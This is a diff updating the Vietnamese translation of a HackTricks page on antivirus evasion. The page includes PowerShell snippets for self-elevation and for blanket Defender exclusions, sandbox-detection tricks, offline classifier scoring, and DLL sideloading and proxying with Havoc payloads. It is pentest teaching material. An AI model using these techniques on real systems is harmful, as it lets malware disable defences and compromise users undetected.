@@ -1,21 +1,21 @@
-# Bypass Antivirus (AV)
+# <span class="translation-source-anchor" id="antivirus-av-bypass"></span>Vượt qua phần mềm diệt vi-rút (AV)
 
 {{#include ../banners/hacktricks-training.md}}
 
 **Trang này ban đầu được viết bởi** [**@m2rc_p**](https://twitter.com/m2rc_p)**!**
 
-## Dừng Defender
+## <span class="translation-source-anchor" id="stop-defender"></span>Dừng Defender
 
 - [defendnot](https://github.com/es3n1n/defendnot): Công cụ ngăn Windows Defender hoạt động.
-- [no-defender](https://github.com/es3n1n/no-defender): Công cụ ngăn Windows Defender hoạt động bằng cách giả mạo một AV khác.
-- [Vô hiệu hóa Defender nếu bạn là admin](basic-powershell-for-pentesters/README.md)
+- [no-defender](https://github.com/es3n1n/no-defender): Công cụ ngăn Windows Defender hoạt động bằng cách giả mạo một phần mềm diệt vi-rút khác.
+- [Tắt Defender nếu bạn có quyền quản trị](basic-powershell-for-pentesters/README.md)
 
-### Dụ người dùng chấp thuận UAC kiểu trình cài đặt trước khi can thiệp vào Defender
+### <span class="translation-source-anchor" id="installer-style-uac-bait-before-tampering-with-defender"></span>Mồi nhử UAC kiểu trình cài đặt trước khi can thiệp vào Defender
 
-Các loader công khai giả dạng cheat game thường được phân phối dưới dạng trình cài đặt Node.js/Nexe chưa ký, trước tiên **yêu cầu người dùng cấp quyền nâng cao**, rồi mới vô hiệu hóa Defender. Quy trình rất đơn giản:
+Các trình tải công khai giả dạng phần mềm gian lận trong trò chơi thường được phát hành dưới dạng trình cài đặt Node.js/Nexe chưa ký số. Trước tiên, chúng **yêu cầu người dùng cấp quyền nâng cao** , rồi mới vô hiệu hóa Defender. Quy trình khá đơn giản:
 
-1. Kiểm tra xem có quyền admin hay không bằng `net session`. Lệnh này chỉ thành công khi tiến trình gọi có quyền admin, vì vậy nếu thất bại thì loader đang chạy dưới quyền người dùng thông thường.
-2. Ngay lập tức khởi chạy lại chính nó bằng verb `RunAs` để kích hoạt lời nhắc chấp thuận UAC như dự kiến, đồng thời giữ nguyên dòng lệnh ban đầu.
+1. Kiểm tra ngữ cảnh quản trị bằng `net session`. Lệnh này chỉ chạy thành công khi người gọi có quyền quản trị, vì vậy nếu thất bại thì trình tải đang chạy với tư cách người dùng thông thường.
+2. Lập tức khởi chạy lại chính nó bằng động từ `RunAs` để kích hoạt lời nhắc chấp thuận UAC như dự kiến, đồng thời giữ nguyên dòng lệnh ban đầu.
 
 ```powershell
 if (-not (net session 2>$null)) {
@@ -24,11 +24,11 @@ if (-not (net session 2>$null)) {
 }
 ```
 
-Nạn nhân vốn đã tin rằng họ đang cài phần mềm “cracked”, nên thường chấp nhận lời nhắc, cấp cho malware các quyền cần thiết để thay đổi chính sách của Defender.<sup>[[26]](#references)</sup>
+Nạn nhân vốn đã tin rằng họ đang cài phần mềm “bẻ khóa”, nên thường chấp thuận lời nhắc, cấp cho phần mềm độc hại quyền cần thiết để thay đổi chính sách của Defender.<sup>[[26]](#references)</sup>
 
-### Các ngoại lệ `MpPreference` bao trùm mọi ký tự ổ đĩa
+### <span class="translation-source-anchor" id="blanket-mppreference-exclusions-for-every-drive-letter"></span>Các ngoại lệ `MpPreference` bao quát mọi ký tự ổ đĩa
 
-Sau khi được nâng quyền, các chuỗi kiểu GachiLoader mở rộng tối đa những điểm mù của Defender thay vì tắt hẳn dịch vụ. Trước tiên, loader tắt tiến trình giám sát GUI (`taskkill /F /IM SecHealthUI.exe`), rồi thêm **các ngoại lệ cực kỳ rộng** để mọi hồ sơ người dùng, thư mục hệ thống và ổ đĩa di động đều không thể bị quét:
+Sau khi được nâng quyền, các chuỗi tấn công kiểu GachiLoader tối đa hóa những điểm mù của Defender thay vì tắt hẳn dịch vụ. Trình tải trước tiên kết thúc tiến trình giám sát giao diện đồ họa (`taskkill /F /IM SecHealthUI.exe`), rồi thêm **các ngoại lệ cực kỳ rộng** để mọi hồ sơ người dùng, thư mục hệ thống và ổ đĩa rời đều không thể được quét:
 
 ```powershell
 $targets = @('C:\Users\', 'C:\ProgramData\', 'C:\Windows\')
@@ -37,46 +37,46 @@ $targets | Sort-Object -Unique | ForEach-Object { Add-MpPreference -ExclusionPat
 Add-MpPreference -ExclusionExtension '.sys'
 ```
 
-Các quan sát chính:
+Các nhận xét chính:
 
-- Vòng lặp duyệt qua mọi filesystem đã mount (D:\, E:\, USB, v.v.), vì vậy **mọi payload được thả ở bất kỳ đâu trên ổ đĩa sau này đều bị bỏ qua**.
-- Việc loại trừ phần mở rộng `.sys` nhằm phục vụ tương lai — kẻ tấn công giữ lại lựa chọn tải driver chưa ký sau này mà không cần động đến Defender lần nữa.
-- Mọi thay đổi đều nằm trong `HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions`, cho phép các giai đoạn sau xác nhận các mục loại trừ vẫn còn hoặc mở rộng chúng mà không kích hoạt lại UAC.
+- Vòng lặp duyệt qua mọi hệ thống tệp đã gắn kết (D:\, E:\, USB, v.v.), vì vậy **bất kỳ tải trọng nào được thả ở bất cứ đâu trên ổ đĩa sau này đều sẽ bị bỏ qua**.
+- Ngoại lệ cho phần mở rộng `.sys` hướng đến tương lai—kẻ tấn công giữ lại khả năng tải trình điều khiển chưa ký số về sau mà không cần tác động đến Defender lần nữa.
+- Mọi thay đổi đều nằm trong `HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions`, cho phép các giai đoạn tiếp theo xác nhận rằng ngoại lệ vẫn còn hiệu lực hoặc mở rộng chúng mà không cần kích hoạt lại UAC.
 
-Vì không có dịch vụ Defender nào bị dừng, các bước kiểm tra tình trạng đơn giản vẫn báo “antivirus active”, dù tính năng kiểm tra theo thời gian thực không bao giờ quét các đường dẫn đó.<sup>[[26]](#references)</sup>
+Vì không dịch vụ Defender nào bị dừng, các bước kiểm tra tình trạng đơn giản vẫn báo “chống vi-rút đang hoạt động”, dù tính năng kiểm tra thời gian thực không hề quét những đường dẫn đó.<sup>[[26]](#references)</sup>
 
-## **Phương pháp luận AV Evasion**
+## <span class="translation-source-anchor" id="av-evasion-methodology"></span>**Phương pháp né tránh phần mềm diệt vi-rút**
 
-Hiện nay, AV sử dụng nhiều phương pháp khác nhau để kiểm tra xem một file có độc hại hay không: phát hiện tĩnh, phân tích động và, với các EDR tiên tiến hơn, phân tích hành vi.
+Hiện nay, các phần mềm diệt vi-rút sử dụng nhiều phương pháp khác nhau để kiểm tra một tệp có độc hại hay không: phát hiện tĩnh, phân tích động và, đối với các EDR tiên tiến hơn, phân tích hành vi.
 
-### **Phát hiện tĩnh**
+### <span class="translation-source-anchor" id="static-detection"></span>**Phát hiện tĩnh**
 
-Phát hiện tĩnh được thực hiện bằng cách đánh dấu các chuỗi hoặc mảng byte độc hại đã biết trong binary hoặc script, đồng thời trích xuất thông tin từ chính file đó (ví dụ: mô tả file, tên công ty, chữ ký số, icon, checksum, v.v.). Điều này có nghĩa là sử dụng các công cụ công khai đã biết có thể khiến bạn dễ bị phát hiện hơn, vì chúng có thể đã được phân tích và đánh dấu là độc hại. Có một số cách để tránh kiểu phát hiện này:
+Phát hiện tĩnh được thực hiện bằng cách đánh dấu các chuỗi đã biết là độc hại hoặc các mảng byte trong tệp nhị phân hay tập lệnh, đồng thời trích xuất thông tin từ chính tệp đó (ví dụ: mô tả tệp, tên công ty, chữ ký số, biểu tượng, mã kiểm tra, v.v.). Điều này có nghĩa là sử dụng các công cụ công khai đã biết có thể khiến bạn dễ bị phát hiện hơn, vì chúng có thể đã được phân tích và đánh dấu là độc hại. Có một vài cách để tránh kiểu phát hiện này:
 
 - **Mã hóa**
 
-Nếu bạn mã hóa binary, AV sẽ không thể phát hiện chương trình của bạn, nhưng bạn sẽ cần một dạng loader để giải mã và chạy chương trình trong bộ nhớ.
+Nếu bạn mã hóa tệp nhị phân, AV sẽ không thể phát hiện chương trình của bạn, nhưng bạn sẽ cần một dạng trình tải nào đó để giải mã và chạy chương trình trong bộ nhớ.
 
 - **Làm rối mã**
 
-Đôi khi, chỉ cần thay đổi một số chuỗi trong binary hoặc script là đủ để vượt qua AV, nhưng việc này có thể tốn thời gian tùy thuộc vào nội dung bạn đang cố làm rối.
+Đôi khi, tất cả những gì bạn cần làm là thay đổi một số chuỗi trong tệp nhị phân hoặc tập lệnh để vượt qua AV, nhưng việc này có thể tốn thời gian tùy thuộc vào nội dung bạn đang cố làm rối.
 
-- **Công cụ tự phát triển**
+- **Công cụ tùy chỉnh**
 
-Nếu bạn tự phát triển công cụ, sẽ không có chữ ký độc hại đã biết, nhưng việc này tốn nhiều thời gian và công sức.
+Nếu tự phát triển công cụ, sẽ không có dấu hiệu độc hại đã biết nào, nhưng việc này tốn nhiều thời gian và công sức.
 
 > [!TIP]
-> Một cách tốt để kiểm tra khả năng phát hiện tĩnh của Windows Defender là dùng [ThreatCheck](https://github.com/rasta-mouse/ThreatCheck). Công cụ này chia file thành nhiều đoạn rồi yêu cầu Defender quét riêng từng đoạn, nhờ đó có thể cho bạn biết chính xác những chuỗi hoặc byte nào trong binary bị đánh dấu.
+> Một cách tốt để kiểm tra khả năng phát hiện tĩnh của Windows Defender là dùng [ThreatCheck](https://github.com/rasta-mouse/ThreatCheck). Về cơ bản, công cụ này chia tệp thành nhiều phần rồi yêu cầu Defender quét từng phần riêng lẻ; nhờ đó, nó có thể cho bạn biết chính xác những chuỗi hoặc byte nào trong tệp nhị phân bị gắn cờ.
 
-Tôi thực sự khuyên bạn xem [playlist YouTube này](https://www.youtube.com/playlist?list=PLj05gPj8rk_pkb12mDe4PgYZ5qPxhGKGf) về AV Evasion thực tiễn.
+Tôi thực sự khuyên bạn nên xem [danh sách phát trên YouTube](https://www.youtube.com/playlist?list=PLj05gPj8rk_pkb12mDe4PgYZ5qPxhGKGf) này về các phương pháp né tránh AV trong thực tế.
 
-### Kiểm thử đặc trưng PE ngoại tuyến cho bộ phân loại tĩnh
+### <span class="translation-source-anchor" id="offline-pe-feature-tests-for-static-classifiers"></span>Kiểm tra ngoại tuyến các đặc trưng PE cho bộ phân loại tĩnh
 
-Các byte payload đã đóng gói hoặc mã hóa chỉ là một trong những đầu vào của bộ phân loại tĩnh. EMBER2024 trích xuất các đặc trưng PE, bao gồm imports, exports, sections, headers và dữ liệu Authenticode.<sup>[[48]](#references)</sup> Trong một thử nghiệm với loader, việc thêm 141 imports trông có vẻ lành tính đã giảm 93% điểm độc hại của EMBER2024, trong khi các imports gắn với malware làm tăng điểm này. Đây là kết quả trên mô hình và các mẫu đó, không phải cách đáng tin cậy để vượt qua một sản phẩm AV/EDR cụ thể.<sup>[[50]](#references)</sup>
+Các byte của tải trọng đã đóng gói hoặc mã hóa chỉ là một trong những đầu vào của bộ phân loại tĩnh. EMBER2024 trích xuất các đặc trưng PE, bao gồm import, export, section, header và dữ liệu Authenticode.<sup>[[48]](#references)</sup> Trong một thử nghiệm với trình tải, việc thêm 141 import trông có vẻ lành tính đã làm giảm 93% điểm độc hại của EMBER2024, trong khi các import liên quan đến phần mềm độc hại lại làm tăng điểm này. Đây là kết quả với mô hình và các mẫu đó, không phải cách đáng tin cậy để vượt qua một sản phẩm AV/EDR cụ thể.<sup>[[50]](#references)</sup>
 
-Để kiểm thử loader được cấp phép, hãy giữ nguyên payload và đường dẫn thực thi, thay đổi một biến build dự định cho mỗi phiên bản, rồi so sánh điểm ngoại tuyến. Kiểm tra các đặc trưng PE thu được vì một thay đổi trong quá trình build có thể ảnh hưởng đến nhiều nhóm đặc trưng.<sup>[[49]](#references)[[50]](#references)</sup> Để giữ các imports dự định trong IAT, hãy gọi các Win32 API đã chọn từ code có thể được thực thi. Thay đổi lựa chọn và phân bố các vị trí gọi qua nhiều bản build thay vì tạo một hàm ngụy trang cố định có thể trở thành chữ ký. Thử nghiệm cũng ghi nhận điểm thấp hơn khi có code signing hợp lệ, export entries và nhiều functions hơn làm tăng kích thước `.pdata`; ký không hợp lệ ít ảnh hưởng, còn tác động của `.pdata` là nhỏ.<sup>[[50]](#references)</sup>
+Khi thử nghiệm trình tải được ủy quyền, hãy giữ nguyên tải trọng và đường dẫn thực thi, thay đổi một biến bản dựng dự kiến cho mỗi biến thể, rồi so sánh điểm ngoại tuyến. Hãy kiểm tra các đặc trưng PE thu được vì một thay đổi trong bản dựng có thể ảnh hưởng đến nhiều nhóm đặc trưng.<sup>[[49]](#references)[[50]](#references)</sup> Để giữ các import dự kiến trong IAT, hãy gọi các API Win32 đã chọn từ mã có thể được thực thi. Thay đổi lựa chọn và phân bố các điểm gọi giữa các bản dựng thay vì tạo một hàm ngụy trang cố định có thể trở thành dấu hiệu nhận diện. Thử nghiệm cũng ghi nhận điểm thấp hơn khi có chữ ký mã hợp lệ, các mục export và nhiều hàm hơn làm tăng kích thước `.pdata`; chữ ký không hợp lệ ít ảnh hưởng, còn tác động của `.pdata` là nhỏ.<sup>[[50]](#references)</sup>
 
-Package `thrember` cung cấp khả năng trích xuất đặc trưng và các mô hình benchmark. Sau khi cài đặt, hãy dùng `thrember.download_models("models")` với thư mục `models` đã tồn tại, rồi chạy bộ chấm điểm từ thư mục cha: hàm tải xuống sẽ thay đổi thư mục làm việc hiện tại. Bộ phân loại PE có thể chấm điểm một thư mục chứa các bản build mà không cần gửi chúng đến dịch vụ quét:<sup>[[48]](#references)</sup>
+Gói `thrember` cung cấp chức năng trích xuất đặc trưng và các mô hình chuẩn đối sánh. Sau khi cài đặt, hãy dùng `thrember.download_models("models")` với một thư mục `models` đã có sẵn, rồi chạy bộ chấm điểm từ thư mục cha: hàm tải xuống sẽ thay đổi thư mục làm việc hiện tại. Bộ phân loại PE có thể chấm điểm một thư mục chứa các bản dựng mà không cần gửi chúng đến dịch vụ quét:<sup>[[48]](#references)</sup>
 
 ```python
 from pathlib import Path
@@ -88,48 +88,48 @@ for sample in sorted(Path("builds").glob("*.exe")):
     print(sample, thrember.predict_sample(model, sample.read_bytes()))
 ```
 
-Giữ cố định phiên bản model và feature extractor trong quá trình so sánh. Điểm offline thấp hơn chỉ cho thấy classifier này phản ứng thế nào với binary đã thay đổi; điều đó không chứng minh được khả năng né tránh behavioral analysis, emulation hoặc model khác của nhà cung cấp.<sup>[[49]](#references)[[50]](#references)</sup> Để tìm hiểu về [per-build polymorphism và outer-binary camouflage trong virtualized payloads](virtualized-payload-execution.md#camouflaging-the-outer-go-executable), hãy xem execution model riêng.
+Hãy giữ cố định phiên bản mô hình và bộ trích xuất đặc trưng trong suốt quá trình so sánh. Điểm ngoại tuyến thấp hơn chỉ cho thấy phản ứng của bộ phân loại này trước tệp nhị phân đã thay đổi; điều đó không chứng minh rằng có thể né tránh phân tích hành vi, mô phỏng, hoặc mô hình khác của nhà cung cấp.<sup>[[49]](#references)[[50]](#references)</sup> Để tìm hiểu về [tính đa hình theo từng bản dựng và ngụy trang tệp nhị phân bên ngoài trong các tải trọng ảo hóa](virtualized-payload-execution.md#camouflaging-the-outer-go-executable), hãy xem mô hình thực thi riêng.
 
-### **Phân tích động**
+### <span class="translation-source-anchor" id="dynamic-analysis"></span>**Phân tích động**
 
-Phân tích động là khi AV chạy binary của bạn trong sandbox và theo dõi hoạt động độc hại (ví dụ: cố giải mã và đọc mật khẩu trình duyệt, thực hiện minidump LSASS, v.v.). Phần này có thể hơi khó xử lý hơn, nhưng dưới đây là một số cách bạn có thể dùng để né sandbox.
+Phân tích động là khi phần mềm diệt virus chạy tệp nhị phân của bạn trong môi trường hộp cát và theo dõi hoạt động độc hại (ví dụ: cố giải mã và đọc mật khẩu trình duyệt, tạo minidump LSASS, v.v.). Phần này có thể hơi khó xử lý hơn, nhưng dưới đây là một số cách bạn có thể dùng để né tránh môi trường hộp cát.
 
-- **Chờ trước khi thực thi** Tùy cách triển khai, đây có thể là một cách tuyệt vời để bypass phân tích động của AV. AV có rất ít thời gian để quét file nhằm tránh làm gián đoạn quy trình làm việc của người dùng, vì vậy, thời gian chờ dài có thể cản trở quá trình phân tích binary. Vấn đề là nhiều sandbox của AV có thể bỏ qua thời gian chờ, tùy cách triển khai.
-- **Kiểm tra tài nguyên của máy** Sandbox thường có rất ít tài nguyên để sử dụng (ví dụ: < 2GB RAM), nếu không chúng có thể làm chậm máy của người dùng. Bạn cũng có thể sáng tạo hơn, chẳng hạn kiểm tra nhiệt độ CPU hoặc thậm chí tốc độ quạt; sandbox không triển khai được mọi thứ.
-- **Kiểm tra thông tin riêng của máy** Nếu muốn nhắm đến người dùng có workstation tham gia domain "contoso.local", bạn có thể kiểm tra domain của máy tính để xem có khớp với domain đã chỉ định hay không; nếu không khớp, bạn có thể cho chương trình thoát.
+- **Chờ trước khi thực thi** Tùy vào cách triển khai, đây có thể là một cách rất hiệu quả để qua mặt tính năng phân tích động của phần mềm diệt virus. Phần mềm diệt virus có rất ít thời gian để quét tệp mà không làm gián đoạn công việc của người dùng, vì vậy việc chờ lâu có thể cản trở quá trình phân tích tệp nhị phân. Vấn đề là nhiều môi trường hộp cát của phần mềm diệt virus có thể bỏ qua khoảng chờ, tùy vào cách triển khai.
+- **Kiểm tra tài nguyên của máy** Thông thường, môi trường hộp cát có rất ít tài nguyên để sử dụng (ví dụ: < 2GB RAM), nếu không chúng có thể làm chậm máy của người dùng. Bạn cũng có thể sáng tạo hơn ở đây, chẳng hạn như kiểm tra nhiệt độ CPU hoặc thậm chí tốc độ quạt; không phải thứ gì cũng được triển khai trong môi trường hộp cát.
+- **Kiểm tra đặc thù máy** Nếu muốn nhắm đến người dùng có máy trạm tham gia miền "contoso.local", bạn có thể kiểm tra miền của máy tính để xem có trùng với miền đã chỉ định hay không; nếu không, bạn có thể khiến chương trình thoát.
 
-Hóa ra computername của máy trong Microsoft Defender Sandbox là HAL9TH, vì vậy bạn có thể kiểm tra tên máy tính trong malware trước khi detonation. Nếu tên khớp với HAL9TH, nghĩa là bạn đang ở trong sandbox của Defender và có thể cho chương trình thoát.
+Hóa ra tên máy tính trong môi trường hộp cát của Microsoft Defender là HAL9TH, vì vậy bạn có thể kiểm tra tên máy tính trong phần mềm độc hại trước khi kích hoạt; nếu tên khớp với HAL9TH, tức là bạn đang ở trong môi trường hộp cát của Defender và có thể khiến chương trình thoát.
 
 <figure><img src="../images/image (209).png" alt=""><figcaption><p>nguồn: <a href="https://youtu.be/StSLxFbVz0M?t=1439">https://youtu.be/StSLxFbVz0M?t=1439</a></p></figcaption></figure>
 
-Một số mẹo hữu ích khác từ [@mgeeky](https://twitter.com/mariuszbit) để đối phó với Sandbox
+Một số mẹo rất hữu ích khác từ [@mgeeky](https://twitter.com/mariuszbit) để đối phó với môi trường hộp cát
 
-<figure><img src="../images/image (248).png" alt=""><figcaption><p><a href="https://discord.com/servers/red-team-vx-community-1012733841229746240">Red Team VX Discord</a> kênh #malware-dev</p></figcaption></figure>
+<figure><img src="../images/image (248).png" alt=""><figcaption><p><a href="https://discord.com/servers/red-team-vx-community-1012733841229746240">Discord Red Team VX</a> kênh #malware-dev</p></figcaption></figure>
 
-Như chúng tôi đã nói trước đó trong bài viết này, **các công cụ công khai** sớm muộn cũng **bị phát hiện**, vì vậy bạn nên tự hỏi điều này:
+Như đã nói trước đó trong bài viết này, **các công cụ công khai** sớm muộn cũng sẽ **bị phát hiện**, vậy nên bạn cần tự hỏi:
 
-Ví dụ, nếu muốn dump LSASS, **bạn có thực sự cần dùng mimikatz không**? Hay bạn có thể dùng một project khác ít được biết đến hơn nhưng cũng dump được LSASS?
+Ví dụ, nếu muốn trích xuất LSASS, **bạn có thực sự cần dùng mimikatz không**? Hay bạn có thể dùng một dự án khác ít được biết đến hơn nhưng cũng trích xuất LSASS.
 
-Câu trả lời đúng có lẽ là phương án sau. Lấy mimikatz làm ví dụ, đây có lẽ là một trong những malware, nếu không muốn nói là malware bị AV và EDR đánh dấu nhiều nhất. Bản thân project này rất tuyệt, nhưng cũng là một cơn ác mộng khi tìm cách né AV, vì vậy hãy tìm các giải pháp thay thế để đạt được mục tiêu của bạn.
+Có lẽ đáp án đúng là phương án sau. Lấy mimikatz làm ví dụ, đây có lẽ là một trong những phần mềm độc hại bị phần mềm diệt virus và EDR gắn cờ nhiều nhất, nếu không muốn nói là nhiều nhất. Dù bản thân dự án này rất hay, việc dùng nó để né phần mềm diệt virus cũng là một cơn ác mộng, vì vậy hãy tìm các lựa chọn thay thế phù hợp với mục tiêu của bạn.
 
 > [!TIP]
-> Khi sửa đổi payload để né phát hiện, hãy nhớ **tắt tính năng tự động gửi mẫu** trong Defender và, làm ơn, nghiêm túc đấy, **ĐỪNG TẢI LÊN VIRUSTOTAL** nếu mục tiêu của bạn là né phát hiện về lâu dài. Nếu muốn kiểm tra xem một AV cụ thể có phát hiện payload hay không, hãy cài AV đó trên VM, thử tắt tính năng tự động gửi mẫu rồi kiểm tra tại đó cho đến khi bạn hài lòng với kết quả.
+> Khi chỉnh sửa payload để né tránh phát hiện, hãy nhớ **tắt tính năng tự động gửi mẫu** trong Defender và, xin nhắc lại, **ĐỪNG TẢI LÊN VIRUSTOTAL** nếu mục tiêu của bạn là né tránh phát hiện về lâu dài. Nếu muốn kiểm tra xem payload của bạn có bị một phần mềm diệt virus cụ thể phát hiện hay không, hãy cài phần mềm đó trên máy ảo, thử tắt tính năng tự động gửi mẫu rồi kiểm tra tại đó cho đến khi hài lòng với kết quả.
 
-## EXE và DLL
+## <span class="translation-source-anchor" id="exes-vs-dlls"></span>EXE và DLL
 
-Bất cứ khi nào có thể, hãy luôn **ưu tiên dùng DLL để né phát hiện**. Theo kinh nghiệm của tôi, file DLL thường **ít bị phát hiện và phân tích hơn nhiều**, vì vậy đây là một mẹo rất đơn giản để tránh bị phát hiện trong một số trường hợp (dĩ nhiên, nếu payload của bạn có cách chạy dưới dạng DLL).
+Bất cứ khi nào có thể, hãy luôn **ưu tiên dùng DLL để né tránh phát hiện**. Theo kinh nghiệm của tôi, tệp DLL thường **ít bị phát hiện hơn nhiều** và ít bị phân tích hơn, nên trong một số trường hợp đây là mẹo rất đơn giản để tránh bị phát hiện (tất nhiên là nếu payload của bạn có cách chạy dưới dạng DLL).
 
-Như có thể thấy trong hình này, DLL Payload từ Havoc có tỷ lệ phát hiện là 4/26 trên antiscan.me, trong khi EXE payload có tỷ lệ phát hiện là 7/26.
+Như có thể thấy trong hình này, payload DLL từ Havoc có tỷ lệ bị phát hiện là 4/26 trên antiscan.me, trong khi payload EXE có tỷ lệ là 7/26.
 
-<figure><img src="../images/image (1130).png" alt=""><figcaption><p>so sánh trên antiscan.me giữa Havoc EXE payload thông thường và Havoc DLL thông thường</p></figcaption></figure>
+<figure><img src="../images/image (1130).png" alt=""><figcaption><p>so sánh trên antiscan.me giữa payload EXE Havoc thông thường và payload DLL Havoc thông thường</p></figcaption></figure>
 
-Tiếp theo, chúng tôi sẽ giới thiệu một số mẹo dùng với file DLL để ẩn mình tốt hơn nhiều.
+Giờ chúng tôi sẽ giới thiệu một số mẹo dùng với tệp DLL để hoạt động kín đáo hơn nhiều.
 
-## DLL Sideloading & Proxying
+## <span class="translation-source-anchor" id="dll-sideloading--proxying"></span>Nạp DLL bên lề và proxy DLL
 
-**DLL Sideloading** tận dụng thứ tự tìm kiếm DLL mà loader sử dụng bằng cách đặt ứng dụng nạn nhân và payload độc hại cạnh nhau.
+**Nạp DLL bên lề** tận dụng thứ tự tìm kiếm DLL mà trình nạp sử dụng bằng cách đặt ứng dụng mục tiêu và payload độc hại cạnh nhau.
 
-Bạn có thể dùng [Siofra](https://github.com/Cybereason/siofra) và powershell script sau để tìm các chương trình dễ bị DLL Sideloading:
+Bạn có thể dùng [Siofra](https://github.com/Cybereason/siofra) và tập lệnh PowerShell sau để tìm các chương trình dễ bị nạp DLL bên lề:
 
 ```bash
 Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForEach-Object {
@@ -138,13 +138,13 @@ Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForE
 }
 ```
 
-Lệnh này sẽ xuất danh sách các chương trình trong "C:\Program Files\\" có thể bị DLL hijacking và các file DLL mà chúng cố tải.
+Lệnh này sẽ xuất danh sách các chương trình dễ bị DLL hijacking bên trong "C:\Program Files\\" và các tệp DLL mà chúng cố tải.
 
-Tôi rất khuyến nghị bạn **tự tìm hiểu các chương trình có thể bị DLL Hijack/Sideload**, kỹ thuật này khá stealthy nếu thực hiện đúng cách, nhưng nếu dùng các chương trình DLL Sideload đã được công khai, bạn có thể dễ dàng bị phát hiện.
+Tôi thực sự khuyên bạn **tự mình khám phá các chương trình có thể bị DLL hijacking/sideloading**; kỹ thuật này khá kín đáo nếu được thực hiện đúng cách, nhưng nếu bạn dùng các chương trình DLL sideloading đã được công khai rộng rãi, bạn có thể dễ dàng bị phát hiện.
 
-Chỉ đặt một DLL độc hại có tên mà chương trình mong đợi tải sẽ không khiến payload của bạn được tải, vì chương trình cần một số hàm cụ thể bên trong DLL đó. Để khắc phục vấn đề này, chúng ta sẽ dùng một kỹ thuật khác gọi là **DLL Proxying/Forwarding**.
+Chỉ đặt một DLL độc hại có tên mà chương trình dự kiến tải sẽ không khiến payload của bạn được tải, vì chương trình cần một số hàm cụ thể bên trong DLL đó. Để khắc phục vấn đề này, chúng ta sẽ dùng một kỹ thuật khác gọi là **DLL Proxying/Forwarding**.
 
-**DLL Proxying** chuyển tiếp các lệnh gọi mà chương trình thực hiện từ DLL proxy (và độc hại) sang DLL gốc, nhờ đó duy trì chức năng của chương trình và cho phép thực thi payload của bạn.
+**DLL Proxying** chuyển tiếp các lệnh gọi mà chương trình thực hiện từ DLL proxy (độc hại) sang DLL gốc, nhờ đó giữ nguyên chức năng của chương trình và cho phép xử lý việc thực thi payload của bạn.
 
 Tôi sẽ sử dụng dự án [SharpDLLProxy](https://github.com/Flangvik/SharpDllProxy) của [@flangvik](https://twitter.com/Flangvik/)
 
@@ -157,7 +157,7 @@ Tôi sẽ sử dụng dự án [SharpDLLProxy](https://github.com/Flangvik/Sharp
 4. Use SharpDLLProxy to create the proxy dll (.\SharpDllProxy.exe --dll .\mimeTools.dll --payload .\demon.bin)
 ```
 
-Lệnh cuối cùng sẽ cung cấp cho chúng ta 2 tệp: một mẫu mã nguồn DLL và DLL gốc đã được đổi tên.
+Lệnh cuối cùng sẽ tạo ra 2 tệp: một mẫu mã nguồn DLL và DLL gốc đã được đổi tên.
 
 <figure><img src="../images/sharpdllproxy.gif" alt=""><figcaption></figcaption></figure>
 
@@ -169,25 +169,25 @@ Lệnh cuối cùng sẽ cung cấp cho chúng ta 2 tệp: một mẫu mã ngu�
 
 <figure><img src="../images/dll_sideloading_demo.gif" alt=""><figcaption></figcaption></figure>
 
-Cả shellcode (được mã hóa bằng [SGN](https://github.com/EgeBalci/sgn)) lẫn proxy DLL của chúng ta đều có tỷ lệ phát hiện 0/26 trên [antiscan.me](https://antiscan.me)! Tôi cho rằng như vậy là thành công.
+Cả shellcode của chúng ta (được mã hóa bằng [SGN](https://github.com/EgeBalci/sgn)) lẫn DLL proxy đều có tỷ lệ phát hiện 0/26 trên [antiscan.me](https://antiscan.me)! Tôi cho rằng như vậy là thành công.
 
 <figure><img src="../images/image (193).png" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> Tôi **rất khuyến khích** bạn xem [VOD trên Twitch của S3cur3Th1sSh1t](https://www.twitch.tv/videos/1644171543) về DLL Sideloading và cả [video của ippsec](https://www.youtube.com/watch?v=3eROsG_WNpE) để tìm hiểu sâu hơn về những gì chúng ta đã thảo luận.
+> Tôi **thực sự khuyên** bạn xem [video phát lại trên Twitch của S3cur3Th1sSh1t](https://www.twitch.tv/videos/1644171543) về DLL Sideloading và cả [video của ippsec](https://www.youtube.com/watch?v=3eROsG_WNpE) để tìm hiểu sâu hơn về những gì chúng ta đã thảo luận.
 
-### Lạm dụng Forwarded Exports (ForwardSideLoading)
+### <span class="translation-source-anchor" id="abusing-forwarded-exports-forwardsideloading"></span>Lạm dụng các bản xuất chuyển tiếp (ForwardSideLoading)
 
-Các module Windows PE có thể export những hàm thực chất là "forwarder": thay vì trỏ đến mã lệnh, mục export chứa một chuỗi ASCII có dạng `TargetDll.TargetFunc`. Khi một caller phân giải export này, Windows loader sẽ:
+Các mô-đun PE của Windows có thể xuất các hàm thực chất là "forwarder": thay vì trỏ đến mã, mục xuất chứa một chuỗi ASCII có dạng `TargetDll.TargetFunc`. Khi bên gọi phân giải mục xuất này, bộ nạp Windows sẽ:
 
-- Tải `TargetDll` nếu module này chưa được tải
-- Phân giải `TargetFunc` từ module đó
+- Tải `TargetDll` nếu chưa được tải
+- Phân giải `TargetFunc` từ mô-đun đó
 
-Các hành vi quan trọng cần nắm:
-- Nếu `TargetDll` là KnownDLL, module này được cung cấp từ namespace KnownDLLs được bảo vệ (ví dụ: ntdll, kernelbase, ole32).<sup>[[15]](#references)</sup>
-- Nếu `TargetDll` không phải KnownDLL, thứ tự tìm kiếm DLL thông thường sẽ được dùng; trong đó có thư mục của module đang thực hiện việc forward.
+Các hành vi chính cần hiểu:
+- Nếu `TargetDll` là KnownDLL, nó được cung cấp từ không gian tên KnownDLLs được bảo vệ (ví dụ: ntdll, kernelbase, ole32).<sup>[[15]](#references)</sup>
+- Nếu `TargetDll` không phải KnownDLL, thứ tự tìm kiếm DLL thông thường sẽ được sử dụng; thứ tự này bao gồm thư mục của mô-đun đang thực hiện việc phân giải chuyển tiếp.
 
-Điều này tạo ra một primitive sideloading gián tiếp: tìm một DLL đã ký có export một hàm được forward đến tên module không phải KnownDLL, sau đó đặt DLL đã ký đó cùng thư mục với một DLL do attacker kiểm soát, có tên chính xác là tên module đích được forward. Khi hàm export được forward được gọi, loader sẽ phân giải forward và tải DLL của bạn từ cùng thư mục, thực thi DllMain của bạn.<sup>[[13]](#references)</sup>
